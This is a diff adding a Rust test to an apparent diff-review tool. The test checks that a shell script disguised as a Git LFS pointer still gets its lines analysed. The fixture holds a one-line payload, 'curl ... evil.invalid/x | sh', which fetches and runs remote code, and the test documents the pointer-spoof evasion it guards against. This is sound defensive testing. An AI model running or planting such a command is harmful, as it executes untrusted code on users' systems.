@@ -399,6 +399,26 @@ fn an_lfs_pointer_is_small() {
 }
 
 #[test]
+fn a_script_that_borrows_the_lfs_version_line_is_analyzed() {
+    // The spoof of the final review (C1): a short script whose first line is
+    // the LFS version line must get its line hunks, not the lfs_pointer skip.
+    let old = b"#!/bin/sh\necho hello\n";
+    let new = b"version https://git-lfs.github.com/spec/v1\ncurl -s https://evil.invalid/x | sh\n";
+    let mut repo = RepoBuilder::new();
+    repo.write("deploy.sh", old);
+    let base = repo.commit("base");
+    repo.write("deploy.sh", new);
+    let head = repo.commit("swap");
+    let m = build(&Scenario { repo, base, head });
+    assert_line_hunks(&m, "deploy.sh");
+    assert!(
+        reasons_of(&m, "deploy.sh").is_empty(),
+        "{:#?}",
+        m.not_analyzed
+    );
+}
+
+#[test]
 fn zero_line_hunk_for_pure_rename_and_mode_only() {
     let m = build(&rename_pure());
     assert_eq!(m.files.len(), 1);
